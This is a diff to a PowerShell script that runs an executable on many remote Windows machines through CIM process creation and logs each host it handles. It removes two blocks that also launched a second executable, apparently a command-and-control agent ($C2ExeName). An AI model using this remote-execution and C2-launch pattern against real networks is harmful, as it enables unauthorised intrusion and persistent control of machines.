@@ -288,11 +288,6 @@ try {
                 Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
                     CommandLine = $exePath
                 } -ErrorAction Stop
-
-                $C2ExePath = Join-Path $localFolder $using:C2ExeName
-                Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
-                    CommandLine = $C2ExePath
-                } -ErrorAction Stop
             } -ErrorAction Stop
 
             Add-Content -LiteralPath $handledHostListPath -Value "$machine+$($hostInfoMapping[$machine]['IPv4'] -join ', ')" -ErrorAction Stop
@@ -394,11 +389,6 @@ try {
                     $exePath = Join-Path $localFolder $using:name
                     Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
                         CommandLine = $exePath
-                    } -ErrorAction Stop
-
-                    $C2ExePath = Join-Path $localFolder $using:C2ExeName
-                    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
-                        CommandLine = $C2ExePath
                     } -ErrorAction Stop
                 } -ErrorAction Stop
 
